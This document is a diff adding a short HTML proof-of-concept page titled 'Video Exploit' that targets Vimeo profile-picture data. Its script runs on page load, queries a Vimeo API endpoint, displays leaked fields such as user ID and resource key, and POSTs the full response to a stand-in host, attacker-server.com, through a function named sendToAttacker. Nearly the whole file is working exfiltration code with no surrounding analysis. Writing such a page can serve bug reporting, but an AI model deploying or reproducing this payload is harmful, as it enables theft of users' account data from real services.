@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Video Exploit</title>
+</head>
+<body>
+    <h1>Vimeo Profile Picture Leak</h1>
+    <div id="results"></div>
+    
+    <script>
+    function fetchProfilePictures() {
+        fetch('https://api.vimeo.com/me/pictures/126779668')
+            .then(response => response.json())
+            .then(data => {
+                displayResults(data);
+                sendToAttacker(data);
+            })
+            .catch(error => {
+                document.getElementById('results').innerHTML = 
+                    `<p>Error: ${error.message}</p>`;
+            });
+    }
+
+    function displayResults(data) {
+        const resultsDiv = document.getElementById('results');
+        resultsDiv.innerHTML = `
+            <h2>Leaked Data:</h2>
+            <p>User ID: ${data.uri.split('/')[3]}</p>
+            <p>Active: ${data.active ? 'Yes' : 'No'}</p>
+            <p>Crop coordinates: ${data.picture_prefs.subrect}</p>
+            <p>Resource key: ${data.resource_key}</p>
+        `;
+    }
+
+    function sendToAttacker(data) {
+        // Send to attacker-controlled server
+        fetch('https://attacker-server.com/collect', {
+            method: 'POST',
+            mode: 'no-cors',
+            body: JSON.stringify(data)
+        });
+    }
+
+    // Execute immediately
+    fetchProfilePictures();
+    </script>
+</body>
+</html>
